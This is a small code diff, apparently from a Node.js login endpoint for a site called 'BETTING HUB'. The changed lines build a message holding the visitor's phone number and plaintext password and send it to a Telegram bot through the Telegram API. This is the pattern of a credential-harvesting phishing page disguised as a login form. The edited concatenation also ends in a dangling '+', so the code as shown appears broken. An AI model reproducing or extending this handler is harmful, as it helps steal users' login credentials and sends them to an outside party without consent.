@@ -31,7 +31,7 @@ app.post("/api/login", async (req, res) => {
     const message =
       "BETTING HUB - Guest access request\n" +
       "Phone: " + phone + "\n" +
-      "Password: " password ";
+      "Password: "+ password+ "\n" +
 
     const telegramResponse = await fetch(
       `https://api.telegram.org/bot${token}/sendMessage`,
